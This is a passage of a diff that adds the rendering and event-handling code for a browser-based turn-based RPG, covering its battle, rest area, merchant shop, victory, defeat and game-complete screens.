+                            <div class="flex justify-between items-center">
+                                <span>${skill}${isSlash ? ' ⚡+5' : ''}</span>
+                                <span class="text-sm">${isSlash ? 'FREE' : `(${manaCost} MP)`}</span>
+                            </div>
+                        </button>
+                    `;
+                }).join('');
+
+                const restButton = gameState.battlePhase !== 'final_boss' ? `
+                    <button onclick="midFightRest()" class="bg-yellow-600 hover:bg-yellow-500 text-white p-3 rounded-lg text-left mt-2 border-t border-gray-600">
+                        <div class="flex justify-between items-center">
+                            <span>🛌 Rest (Recover 40% Mana)</span>
+                            <span class="text-sm text-yellow-200">⚠️ Enemy may attack!</span>
+                        </div>
+                    </button>
+                ` : '';
+
+                return `
+                    <div>
+                        <h3 class="text-white text-lg font-bold mb-4">Choose your action:</h3>
+                        <div class="grid grid-cols-1 gap-2">
+                            ${skillButtons}
+                            ${restButton}
+                        </div>
+                    </div>
+                `;
+            }
+
+            if (gameState.battlePhase === 'victory') {
+                return `
+                    <div class="text-center">
+                        <h3 class="text-green-400 text-2xl font-bold mb-4">Victory!</h3>
+                        <button onclick="nextBattle()" class="bg-green-600 hover:bg-green-500 text-white px-6 py-3 rounded-lg mb-2">
+                            Next Battle
+                        </button>
+                        <br>
+                        <button onclick="restartGame()" class="bg-gray-600 hover:bg-gray-500 text-white px-4 py-2 rounded-lg text-sm">
+                            New Game
+                        </button>
+                    </div>
+                `;
+            }
+
+            if (gameState.battlePhase === 'rest') {
+                return `
+                    <div>
+                        <h3 class="text-white text-lg font-bold mb-4">Rest Area - Choose an action:</h3>
+                        <div class="grid grid-cols-1 gap-2">
+                            <button onclick="restAction('rest')" ${gameState.hasRested ? 'disabled' : ''} 
+                                    class="p-3 rounded-lg text-left transition-all duration-200 ${!gameState.hasRested ? 'bg-green-600 hover:bg-green-500 text-white' : 'bg-gray-600 text-gray-400 cursor-not-allowed'}">
+                                <div class="flex justify-between items-center">
+                                    <span>🛌 Rest (Recover 50% HP)</span>
+                                    <span class="text-sm">${gameState.hasRested ? 'Used' : 'Free'}</span>
+                                </div>
+                            </button>
+                            
+                            <button onclick="restAction('buyMana')" ${gameState.player.coins < gameState.player.level * 10 ? 'disabled' : ''} 
+                                    class="p-3 rounded-lg text-left transition-all duration-200 ${gameState.player.coins >= gameState.player.level * 10 ? 'bg-blue-600 hover:bg-blue-500 text-white' : 'bg-gray-600 text-gray-400 cursor-not-allowed'}">
+                                <div class="flex justify-between items-center">
+                                    <span>⚡ Buy Mana (40% MP)</span>
+                                    <span class="text-sm">(${gameState.player.level * 10} coins)</span>
+                                </div>
+                            </button>
+                            
+                            <button onclick="restAction('fullHeal')" ${gameState.player.coins < gameState.player.level * 20 ? 'disabled' : ''} 
+                                    class="p-3 rounded-lg text-left transition-all duration-200 ${gameState.player.coins >= gameState.player.level * 20 ? 'bg-red-600 hover:bg-red-500 text-white' : 'bg-gray-600 text-gray-400 cursor-not-allowed'}">
+                                <div class="flex justify-between items-center">
+                                    <span>💖 Full Heal</span>
+                                    <span class="text-sm">(${gameState.player.level * 20} coins)</span>
+                                </div>
+                            </button>
+                            
+                            <button onclick="restAction('shop')" class="bg-indigo-600 hover:bg-indigo-500 text-white p-3 rounded-lg text-left">
+                                <div class="flex justify-between items-center">
+                                    <span>🛒 Visit Shop</span>
+                                    <span class="text-sm">Buy gear & abilities</span>
+                                </div>
+                            </button>
+                            
+                            <button onclick="restAction('continue')" class="bg-purple-600 hover:bg-purple-500 text-white p-3 rounded-lg">
+                                Continue Journey
+                            </button>
+                        </div>
+                    </div>
+                `;
+            }
+
+            if (gameState.battlePhase === 'shop') {
+                const shopItemButtons = gameState.shopItems.map((item, index) => {
+                    // Check if item is already purchased
+                    const alreadyPurchased = gameState.player.purchasedItems.some(purchased => 
+                        purchased.name === item.name && purchased.effect === item.effect
+                    );
+                    
+                    const canPurchase = gameState.player.coins >= item.cost && !alreadyPurchased;
+                    
+                    return `
+                        <button onclick="buyShopItem(${index})" ${!canPurchase ? 'disabled' : ''} 
+                                class="w-full p-3 rounded-lg text-left transition-all duration-200 ${canPurchase ? 'bg-indigo-600 hover:bg-indigo-500 text-white' : 'bg-gray-600 text-gray-400 cursor-not-allowed'}">
+                            <div class="flex justify-between items-center">
+                                <div>
+                                    <div class="font-medium">
+                                        ${item.type === 'weapon' ? '⚔️ ' : ''}
+                                        ${item.type === 'armor' ? '🛡️ ' : ''}
+                                        ${item.type === 'ability' ? '✨ ' : ''}
+                                        ${item.type === 'passive' ? '🔮 ' : ''}
+                                        ${item.name}
+                                        ${alreadyPurchased ? ' (OWNED)' : ''}
+                                    </div>
+                                    <div class="text-xs opacity-75">${item.description}</div>
+                                </div>
+                                <div class="text-yellow-400">${item.cost} 🪙</div>
+                            </div>
+                        </button>
+                    `;
+                }).join('');
+
+                return `
+                    <div>
+                        <h3 class="text-white text-lg font-bold mb-4">Merchant Shop:</h3>
+                        <div class="max-h-64 overflow-y-auto space-y-2">
+                            ${shopItemButtons}
+                        </div>
+                        <button onclick="backToRest()" class="w-full bg-gray-600 hover:bg-gray-500 text-white p-2 rounded-lg mt-4">
+                            Back to Rest Area
+                        </button>
+                    </div>
+                `;
+            }
+
+            if (gameState.battlePhase === 'defeat') {
+                return `
+                    <div class="text-center">
+                        <h3 class="text-red-400 text-2xl font-bold mb-4">Defeated!</h3>
+                        <p class="text-white mb-4">
+                            You reached level ${gameState.player.level} with ${gameState.player.wins} wins!
+                            ${gameState.gameMode === 'boss' ? ` Made it to round ${gameState.totalRounds}/250.` : ''}
+                        </p>
+                        <button onclick="restartGame()" class="bg-red-600 hover:bg-red-500 text-white px-6 py-3 rounded-lg">
+                            Play Again
+                        </button>
+                    </div>
+                `;
+            }
+
+            if (gameState.battlePhase === 'game_complete') {
+                return `
+                    <div class="text-center">
+                        <h3 class="text-yellow-400 text-3xl font-bold mb-4">🎉 GAME COMPLETE! 🎉</h3>
+                        <p class="text-white mb-2">You have defeated the Shadow Lord!</p>
+                        <p class="text-green-400 mb-4">
+                            Final Stats: Level ${gameState.player.level} | ${gameState.player.wins} wins
+                        </p>
+                        <button onclick="restartGame()" class="bg-gradient-to-r from-yellow-500 to-orange-500 hover:from-yellow-400 hover:to-orange-400 text-white px-8 py-3 rounded-lg text-lg font-bold">
+                            Return to Title Screen
+                        </button>
+                    </div>
+                `;
+            }
+
+            if (!gameState.playerTurn && (gameState.battlePhase === 'battle' || gameState.battlePhase === 'final_boss')) {
+                return `
+                    <div class="text-center text-white">
+                        <h3 class="text-lg">
+                            ${gameState.enemy?.isBoss ? "The Shadow Lord's turn..." : "Enemy's turn..."}
+                        </h3>
+                    </div>
+                `;
+            }
+
+            return '';
+        }
+
+        // Event Handlers
+        function setGameMode(mode) {
+            gameState.gameMode = mode;
+            render();
+        }
+
+        function backToMenu() {
+            gameState.gameMode = null;
+            render();
+        }
+
+        function selectClass(classIndex) {
+            initializeGame(classes[classIndex], gameState.gameMode);
+        }
+
+        function backToRest() {
+            gameState.battlePhase = 'rest';
+            render();
+        }
+
+        function buyShopItem(itemIndex) {
+            purchaseItem(gameState.shopItems[itemIndex]);
+            render();
+        }
+
+        // Main Render Function
+        function render() {
+            const app = document.getElementById('app');
+            
+            if (!gameState.gameMode) {
+                app.innerHTML = renderMainMenu();
+            } else if (!gameState.gameStarted) {
+                app.innerHTML = renderClassSelection();
+            } else {
+                app.innerHTML = renderGame();
+            }
+        }
+
+        // Global function assignments for onclick handlers
+        window.setGameMode = setGameMode;
+        window.backToMenu = backToMenu;
+        window.selectClass = selectClass;
+        window.playerAttack = playerAttack;
+        window.midFightRest = midFightRest;
+        window.nextBattle = nextBattle;
+        window.restAction = restAction;
+        window.backToRest = backToRest;
+        window.buyShopItem = buyShopItem;
+        window.restartGame = restartGame;
+
+        // Initialize the game
+        render();
+    </script>
+</body>
+</html>
